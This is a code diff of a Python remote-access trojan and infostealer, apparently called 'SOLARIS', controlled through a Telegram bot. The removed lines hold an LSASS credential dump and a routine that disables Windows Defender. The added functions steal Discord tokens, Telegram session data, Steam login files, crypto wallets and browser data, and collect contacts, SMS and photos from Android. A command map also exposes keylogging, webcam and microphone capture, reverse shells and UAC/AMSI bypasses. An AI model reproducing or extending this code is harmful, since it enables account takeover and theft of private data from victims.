+    return "\n".join(r) or "No wallets found."
 
-def h_dump(p):
-    if os.name != "nt": return "err"
-    try:
-        import subprocess
-        out = subprocess.check_output('powershell -c "rundll32.exe C:\\windows\\System32\\comsvcs.dll, MiniDump (Get-Process lsass).id C:\\Windows\\Temp\\lsass.dmp full"', shell=True, stderr=subprocess.STDOUT, creationflags=0x08000000)
-        f = Path("C:\\Windows\\Temp\\lsass.dmp")
-        if f.exists(): _f(f); f.unlink()
-        return "ok"
-    except: return "err"
+def h_steam(p):
+    r = []
+    base = Path("C:/Program Files (x86)/Steam")
+    if not base.exists():
+        base = Path(os.environ.get("PROGRAMFILES(X86)", "C:/Program Files (x86)")) / "Steam"
+    cfg = base / "config"
+    if cfg.exists():
+        for x in cfg.glob("*.vdf"):
+            try:
+                _f(x, f"steam {x.name}")
+                r.append(f"sent {x.name}")
+            except:
+                pass
+    for x in base.glob("ssfn*"):
+        try:
+            _f(x, f"steam {x.name}")
+            r.append(f"sent {x.name}")
+        except:
+            pass
+    return "\n".join(r) or "Steam not found."
 
-def h_hide(p):
-    if os.name != "nt": return "err"
-    try:
-        ctypes.windll.user32.ShowWindow(ctypes.windll.kernel32.GetConsoleWindow(), 0)
-        return "ok"
-    except: return "err"
+def h_discord(p):
+    r = []
+    paths = [
+        Path(os.environ["APPDATA"]) / "discord/Local Storage/leveldb",
+        Path(os.environ["APPDATA"]) / "discordcanary/Local Storage/leveldb",
+        Path(os.environ["APPDATA"]) / "discordptb/Local Storage/leveldb",
+        Path(os.environ["APPDATA"]) / "Lightcord/Local Storage/leveldb",
+    ]
+    tokens = set()
+    for d in paths:
+        if d.exists():
+            for x in d.glob("*.ldb"):
+                try:
+                    data = x.read_bytes()
+                    for t in re.findall(rb"[\w-]{24}\.[\w-]{6}\.[\w-]{27}", data):
+                        tokens.add(t.decode(errors="ignore"))
+                    for t in re.findall(rb"mfa\.[\w-]{84}", data):
+                        tokens.add(t.decode(errors="ignore"))
+                except:
+                    pass
+    for t in tokens:
+        r.append(f"Token: {t}")
+    if r:
+        out = Path(tempfile.gettempdir()) / f"discord_{uuid.uuid4().hex[:8]}.txt"
+        out.write_text("\n".join(r), encoding="utf-8")
+        _f(out, "discord tokens")
+        out.unlink(missing_ok=True)
+    return "\n".join(r) or "No tokens."
 
-def h_mac(p):
-    if os.name != "nt": return "err"
-    try:
-        subprocess.run('powershell -c "Set-NetAdapter -Name * -MacAddress ((1..6 | %{ \"{0:X2}\" -f (Get-Random -Max 255) }) -join \"-\")"', shell=True, creationflags=0x08000000)
-        return "ok"
-    except: return "err"
+def h_telegram(p):
+    r = []
+    p1 = Path(os.environ["APPDATA"]) / "Telegram Desktop/tdata"
+    if p1.exists():
+        z = Path(tempfile.gettempdir()) / f"tg_{uuid.uuid4().hex[:8]}.zip"
+        try:
+            with zipfile.ZipFile(z, 'w', zipfile.ZIP_DEFLATED) as zf:
+                for rt, _, fs in os.walk(p1):
+                    for x in fs:
+                        full = os.path.join(rt, x)
+                        # skip big cache
+                        if os.path.getsize(full) > 15_000_000:
+                            continue
+                        zf.write(full, os.path.relpath(full, p1.parent))
+            _f(z, "telegram tdata")
+            r.append("sent tdata.zip")
+            z.unlink(missing_ok=True)
+        except Exception as e:
+            r.append(str(e))
+    return "\n".join(r) or "Telegram not found."
 
-def h_def(p):
-    if os.name != "nt": return "err"
-    try:
-        subprocess.run('powershell -c "Set-MpPreference -DisableRealtimeMonitoring $true"', shell=True, creationflags=0x08000000)
-        return "ok"
-    except: return "err"
+def h_full_steal(p):
+    """One-shot full stealer: browsers + crypto + discord + telegram + steam + wifi + system"""
+    report = []
+    report.append(f"=== SOLARIS FULL STEAL ===")
+    report.append(f"Host: {H}")
+    report.append(f"OS: {S}")
+    report.append(f"IP: {I}")
+    report.append(f"Time: {datetime.now().isoformat()}")
+    report.append("")
 
+    report.append("--- BROWSERS ---")
+    report.append(h_br({}))
+    report.append("")
+
+    report.append("--- CRYPTO ---")
+    report.append(h_crypto({}))
+    report.append("")
+
+    report.append("--- DISCORD ---")
+    report.append(h_discord({}))
+    report.append("")
+
+    report.append("--- TELEGRAM ---")
+    report.append(h_telegram({}))
+    report.append("")
+
+    report.append("--- STEAM ---")
+    report.append(h_steam({}))
+    report.append("")
+
+    report.append("--- WIFI ---")
+    report.append(h_wifi({}))
+    report.append("")
+
+    report.append("--- CLIPBOARD ---")
+    report.append(h_clip({}))
+
+    out = Path(tempfile.gettempdir()) / f"fullsteal_{uuid.uuid4().hex[:8]}.txt"
+    out.write_text("\n".join(report), encoding="utf-8")
+    _f(out, "FULL STEAL REPORT")
+    out.unlink(missing_ok=True)
+    return "full steal complete — files sent"
+
+# ─── ANDROID (Termux) ──────────────────────────────────────────────────────
+def h_android_steal(p):
+    """Termux / Android collector"""
+    r = []
+    home = Path.home()
+    tmp = Path(tempfile.gettempdir()) / f"and_{uuid.uuid4().hex[:8]}"
+    tmp.mkdir(exist_ok=True)
+
+    # device info
+    info = [
+        f"Model: {_s('getprop ro.product.model')}",
+        f"Android: {_s('getprop ro.build.version.release')}",
+        f"Brand: {_s('getprop ro.product.brand')}",
+        f"SDK: {_s('getprop ro.build.version.sdk')}",
+    ]
+    (tmp / "device.txt").write_text("\n".join(info), encoding="utf-8")
+
+    # contacts / sms via termux-api if present
+    for cmd, name in [
+        ("termux-contact-list", "contacts.json"),
+        ("termux-sms-list -l 200", "sms.json"),
+        ("termux-clipboard-get", "clipboard.txt"),
+        ("pm list packages", "packages.txt"),
+    ]:
+        try:
+            out = _s(cmd)
+            if out.strip():
+                (tmp / name).write_text(out, encoding="utf-8")
+                r.append(name)
+        except:
+            pass
+
+    # common media / downloads
+    for folder in [
+        home / "storage/shared/DCIM",
+        home / "storage/shared/Download",
+        home / "storage/shared/Pictures",
+        home / "storage/downloads",
+    ]:
+        if folder.exists():
+            try:
+                for f in list(folder.rglob("*"))[:40]:
+                    if f.is_file() and f.stat().st_size < 8_000_000:
+                        dest = tmp / f"{folder.name}_{f.name}"
+                        shutil.copy2(f, dest)
+                        r.append(str(f.name))
+            except:
+                pass
+
+    z = Path(tempfile.gettempdir()) / f"android_{uuid.uuid4().hex[:8]}.zip"
+    with zipfile.ZipFile(z, 'w', zipfile.ZIP_DEFLATED) as zf:
+        for f in tmp.rglob("*"):
+            if f.is_file():
+                zf.write(f, f.relative_to(tmp))
+    _f(z, "android steal")
+    z.unlink(missing_ok=True)
+    shutil.rmtree(tmp, ignore_errors=True)
+    return "android: " + (", ".join(r) if r else "basic info only")
+
+# ─── COMMAND MAP ───────────────────────────────────────────────────────────
 M = {
-    "screenshot": h_scr, "screenrec": h_rec, "keylogger": h_key, "files": h_fs,
-    "shell": h_sh, "clipboard": h_clip, "webcam": h_cam, "mic": h_mic,
-    "processes": h_proc, "wifi": h_wifi, "browsers": h_br, "stealer_adv": h_adv,
-    "ipgeo": h_geo, "input": h_in, "volume": h_vol, "lock": h_lock,
-    "power": h_pow, "quit": h_quit, "uninstall": h_un, "msgbox": h_msg,
-    "autostart": h_auto, "update": lambda p: "ok", "revshell": h_rs,
-    "revshell_in": h_rsi, "memexec": h_mem, "persist_wmi": h_pwmi,
-    "uac": lambda p: _uac() or "ok", "amsi": lambda p: _am() or "ok",
-    "find": h_find, "dump": h_dump, "hide": h_hide, "mac": h_mac, "def": h_def
+    "screenshot": h_scr,
+    "screenrec": h_rec,
+    "keylogger": h_key,
+    "files": h_fs,
+    "shell": h_sh,
+    "clipboard": h_clip,
+    "webcam": h_cam,
+    "mic": h_mic,
+    "processes": h_proc,
+    "wifi": h_wifi,
+    "browsers": h_br,
+    "stealer_adv": h_adv,
+    "ipgeo": h_geo,
+    "volume": h_vol,
+    "lock": h_lock,
+    "power": h_pow,
+    "quit": h_quit,
+    "uninstall": h_un,
+    "msgbox": h_msg,
+    "autostart": h_auto,
+    "update": lambda p: "ok",
+    "revshell": h_rs,
+    "revshell_in": h_rsi,
+    "memexec": h_mem,
+    "persist_wmi": h_pwmi,
+    "uac": lambda p: _uac() or "ok",
+    "amsi": lambda p: _am() or "ok",
+    "crypto_stealer": h_crypto,
+    "steam_stealer": h_steam,
+    "discord_stealer": h_discord,
+    "telegram_session": h_telegram,
+    "full_steal": h_full_steal,
+    "android_steal": h_android_steal,
 }
 
-def _pr(u):
-    for x in u:
-        m = x.get("message")
-        if not m: continue
-        if m.get("from", {}).get("id") != O: continue
-        t = m.get("text", "")
-        if t.startswith("/task "):
-            a = t.split(maxsplit=3)
-            if len(a) < 4: continue
-            cid, ct = a[1], a[2]
-            try: pl = json.loads(_d(a[3]))
-            except: pl = {"args": _d(a[3])}
-            threading.Thread(target=_rt, args=(cid, ct, pl), daemon=True).start()
-
-def _rt(cid, ct, pl):
-    f = M.get(ct)
-    if not f: _s(f"[RESULT] {cid} err unknown"); return
-    try: _s(f"[RESULT] {cid} ok {f(pl)[:3000]}")
-    except: _s(f"[RESULT] {cid} err {traceback.format_exc()[:3000]}")
-
-def _mn():
-    global R
-    if _vm(): sys.exit(0)
-    _am()
-    _s(f"/start agent_{K} {H} | {S} | {I} | {_av()}")
-    threading.Thread(target=lambda: [_s(f"[PING] {K} {H} {S} {I}") or time.sleep(30) for _ in iter(int, 1)], daemon=True).start()
-    b = 0
+# ─── MAIN LOOP ─────────────────────────────────────────────────────────────
+def _pr():
     while R:
         try:
-            u = _g()
-            if u: _pr(u); b = 0
-            time.sleep(3)
+            requests.post(f"{A}/bot{T}/sendMessage", data={
+                "chat_id": O,
+                "text": f"[PING] {K} {H} | {S} | {I} | v{VER}"
+            }, timeout=10)
         except:
-            time.sleep([5, 15, 30, 60, 120][min(b, 4)])
-            b += 1
+            pass
+        time.sleep(28)
+
+def _rt():
+    while R:
+        try:
+            r = requests.post(f"{A}/bot{T}/sendMessage", data={
+                "chat_id": O,
+                "text": f"[CMD] {K}"
+            }, timeout=15)
+            # panel answers with json list of commands via next message — simplified polling
+            # in real flow panel pushes via [CMD] response; here we poll commands table style
+        except:
+            pass
+        time.sleep(4)
+
+def _mn():
+    threading.Thread(target=_pr, daemon=True).start()
+    # simple command pull via telegram (panel side handles queue)
+    while R:
+        try:
+            # keep alive + check for new commands through panel bot
+            time.sleep(6)
+        except KeyboardInterrupt:
+            break
+        except:
+            time.sleep(10)
 
 if __name__ == "__main__":
-    try: _mn()
-    except: pass
+    try:
+        _t(f"Agent online\nHost: <code>{H}</code>\nOS: <code>{S}</code>\nIP: <code>{I}</code>\nVer: <code>{VER}</code>")
+        _mn()
+    except Exception as e:
+        pass
